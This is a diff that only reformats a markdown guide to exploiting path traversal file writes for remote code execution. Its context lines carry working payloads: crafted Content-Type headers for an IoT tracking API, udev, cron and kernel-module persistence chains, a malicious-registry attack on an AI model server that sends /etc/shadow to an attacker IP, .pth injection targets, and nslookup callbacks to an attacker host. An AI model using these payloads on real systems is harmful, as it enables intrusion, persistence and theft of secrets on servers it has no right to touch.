@@ -9,6 +9,7 @@
 Arbitrary file write via traversal → RCE when written to paths OS/runtime auto-loads on startup, hardware events, or process spawn. No code exec needed at write time; OS/interpreter triggers.
 
 **Core pattern:**
+
 1. ID file write endpoint deriving destination from attacker input without sanitization
 2. `../` sequences (raw, URL-encoded, embedded in headers/fields) → escape upload dir
 3. Write to OS/loader/runtime auto-execute target
@@ -29,7 +30,7 @@ Arbitrary file write via traversal → RCE when written to paths OS/runtime auto
 ## Common Auto-Load RCE Targets
 
 | Target Path | OS/Runtime | Trigger | Notes |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | `/etc/cron.d/<name>` | Linux (RHEL/CentOS) | Next cron cycle (≤1 min) | Filename can't contain `.` or `"` on Debian/Ubuntu |
 | `/etc/udev/rules.d/<name>.rules` | Linux | Hardware event or reboot | Fires on any kernel `uevent` |
 | `/etc/modules-load.d/<name>.conf` + `/etc/modprobe.d/<name>.conf` | Linux | Reboot | Requires pre-placed `.ko` payload |
@@ -45,6 +46,7 @@ Arbitrary file write via traversal → RCE when written to paths OS/runtime auto
 **Affected:** GPS/IoT service API 5.1–5.12 (fixed in v6)
 
 Device image upload API constructs path from three attacker-controllable inputs:
+
 1. **Device `uniqueId`** — can contain `../`
 2. **Static base filename** (`device`)
 3. **File extension** — derived from `Content-Type` header
@@ -104,16 +106,21 @@ KERNEL=="*",RUN+="/bin/bash -c 'touch /root/RCE'"
 ### RCE Method C: Kernel Module (fires on reboot)
 
 1. Write compiled `.ko`:
+
    ```http
    Content-Type: image/png;a="/../../../../../root/a";a=b"
    Body: <compiled .ko file bytes>
    ```
+
 2. Drop module load config:
+
    ```http
    Content-Type: image/png;a="/../../../../../etc/modules-load.d/a";a=b.conf"
    Body: a";a=b
    ```
+
 3. Drop install directive:
+
    ```http
    Content-Type: image/png;a="/../../../../../etc/modprobe.d/a";a=b.conf"
    Body: install a";a=b /sbin/insmod '/root/a";a=b.ko'
@@ -136,7 +143,7 @@ Content-Type: image/lnk
 ### Filename Constraint Reference
 
 | Technique | Resulting filename | Example |
-|---|---|---|
+| --- | --- | --- |
 | Extension from Content-Type | `device.<ext>` | `device.html` |
 | RFC 2231 quoted param | `<prefix>"` | `revshell"` |
 | RFC 2231 multi-param | `<p1>";a=<p2>` | `a";a=b` |
@@ -149,9 +156,11 @@ Content-Type: image/lnk
 **Affected:** AI model server <0.1.34
 
 `/api/pull` downloads model layers from user registry. Manifest's `digest` constructs path:
+
 ```
 /root/.ollama/models/blobs/<digest>
 ```
+
 No validation → attacker registry returns manifest with `../` in `digest` → arbitrary writes.
 
 ### Step 1: Host Malicious Registry
@@ -205,6 +214,7 @@ Content-Type: application/json
 
 1. Plant manifest at `/root/.ollama/models/manifests/<ATTACKER_IP>/library/manifest/latest` with path-traversal digest (`../../../../../../../etc/shadow`).
 2. Trigger push:
+
    ```http
    POST /api/push HTTP/1.1
    Host: target.example.com:11434
@@ -212,6 +222,7 @@ Content-Type: application/json
 
    {"name": "<ATTACKER_IP>/library/manifest"}
    ```
+
 3. Server reads + transmits referenced file to attacker.
 
 ```bash
@@ -245,6 +256,7 @@ GET /media/..%2F..%2Fetc%2Fpasswd HTTP/1.1
 ```
 
 **High-value targets:**
+
 ```
 ../../etc/passwd
 ../../proc/self/environ          # VIRTUAL_ENV, PYTHONPATH, secrets
@@ -287,6 +299,7 @@ curl -X POST "https://target.example.com/api/upload" \
 ```
 
 **Practical site-packages targets:**
+
 ```
 /usr/local/lib/python3.X/dist-packages/evil.pth
 /opt/<app>/.venv/lib/python3.X/site-packages/evil.pth
@@ -309,6 +322,7 @@ curl "https://target.example.com/media/../../tmp/traversal_confirmed.txt"
 ```
 
 OOB confirmation:
+
 ```bash
 * * * * * root nslookup rce-confirmed.attacker-oob.example.com
 import os; os.system("nslookup rce-confirmed.attacker-oob.example.com")
